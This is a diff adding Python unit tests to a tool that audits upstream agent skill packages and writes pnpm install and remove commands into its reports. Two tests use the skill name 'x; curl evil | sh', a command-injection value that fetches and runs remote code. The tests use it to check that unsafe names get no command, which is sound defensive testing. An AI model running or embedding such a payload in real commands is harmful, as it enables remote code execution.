@@ -522,7 +522,7 @@ class UpstreamSources(unittest.TestCase):
     def seen(self) -> dict:
         return json.loads((self.audit / "upstream" / "seen.json").read_text())
 
-    def lock(self, name: str, path: str) -> None:
+    def lock(self, name: str, path: str, commit: str | None = None) -> None:
         f = self.home / ".agents" / ".skill-lock.json"
         f.parent.mkdir(parents=True, exist_ok=True)
         f.write_text(
@@ -535,6 +535,7 @@ class UpstreamSources(unittest.TestCase):
                             "skillPath": path + "/SKILL.md",
                             "skillFolderHash": "t1",
                             "updatedAt": "2026-10-01T00:00:00.000Z",
+                            **({"commit": commit} if commit else {}),
                         }
                     }
                 }
@@ -718,6 +719,71 @@ class UpstreamSources(unittest.TestCase):
         self.assertEqual(proc.returncode, 0, proc.stderr)
         got = json.loads(ledger.read_text())["entries"][0]
         self.assertEqual(got["upstream"], "gone")
+
+    def test_ahead_install_gets_no_downgrade_command(self):
+        self.publish({"skills/foo/SKILL.md": SKILL % ("foo", "foo")}, "v1.0.0")
+        later = self.publish({"skills/foo/SKILL.md": SKILL % ("foo", "later")})
+        self.lock("foo", "skills/foo", commit=later)
+        report = self.run_check()
+        self.assertEqual(report["entries"][0]["state"], "ahead")
+        self.assertEqual(report["groups"]["new"], [self.FOO])
+        self.assertIn(self.FOO, self.md())
+        self.assertNotIn("pnpm dlx skills add", self.md())
+
+    def test_seen_is_not_saved_when_the_report_cannot_be_written(self):
+        self.publish({"skills/foo/SKILL.md": SKILL % ("foo", "foo")}, "v1.0.0")
+        # A folder where the report file belongs makes the write fail.
+        (self.audit / "upstream" / ("%s.md" % date.today().isoformat())).mkdir()
+        proc = self.cli("upstream", "check")
+        self.assertEqual(proc.returncode, 2)
+        self.assertNotIn("Traceback", proc.stderr)
+        self.assertFalse((self.audit / "upstream" / "seen.json").exists())
+
+    def test_unsafe_skill_name_gets_no_command(self):
+        bad = "x; curl evil | sh"
+        self.publish({"skills/foo/SKILL.md": SKILL % (bad, "foo")}, "v1.0.0")
+        report = self.run_check()
+        self.assertEqual(report["groups"]["new"], [self.FOO])
+        md = self.md()
+        self.assertNotIn("pnpm dlx", md)
+        self.assertNotIn("curl", md.replace("x; curl evil | sh", ""))
+        self.assertIn("(no command — unsafe name)", md)
+
+    def test_unsafe_lock_name_gets_no_remove_command(self):
+        self.lock("x; curl evil | sh", "skills/foo")
+        self.decided_foo("install")
+        self.unskill("v2.0.0")
+        self.run_check()
+        self.assertNotIn("pnpm dlx skills remove", self.md())
+        self.assertIn("(no command — unsafe name)", self.md())
+
+    def test_run_that_read_a_source_is_a_normal_report_when_entries_fail(self):
+        self.lock("foo", "skills/foo")
+        lock = self.home / ".agents" / ".skill-lock.json"
+        data = json.loads(lock.read_text())
+        data["skills"]["foo"]["sourceType"] = "local"
+        lock.write_text(json.dumps(data))
+        self.decided_foo("install")
+        report = self.run_check()
+        self.assertEqual({e["state"] for e in report["entries"]}, {"unreachable"})
+        names = sorted(p.name for p in (self.audit / "upstream").glob("2*.json"))
+        self.assertEqual(names, ["%s.json" % date.today().isoformat()])
+
+    def test_old_report_without_items_is_named_for_decide_and_seed(self):
+        folder = self.audit / "upstream"
+        old = folder / "2026-12-16.json"
+        old.write_text(json.dumps({"schema": 1, "entries": []}))
+        proc = self.cli("upstream", "decide", self.FOO, "watch", "--reason", "r")
+        self.assertEqual(proc.returncode, 2)
+        self.assertIn("no items", proc.stderr)
+        self.assertIn("2026-12-16.json", proc.stderr)
+        seed = self.tmp / "seed.md"
+        seed.write_text(
+            "## Seed\n\n| Item | Decision | Reason |\n| --- | --- | --- |\n"
+        )
+        proc = self.cli("upstream", "seed", str(seed))
+        self.assertEqual(proc.returncode, 2)
+        self.assertIn("no items", proc.stderr)
 
     def test_check_fails_on_bad_seen(self):
         seen = self.audit / "upstream" / "seen.json"
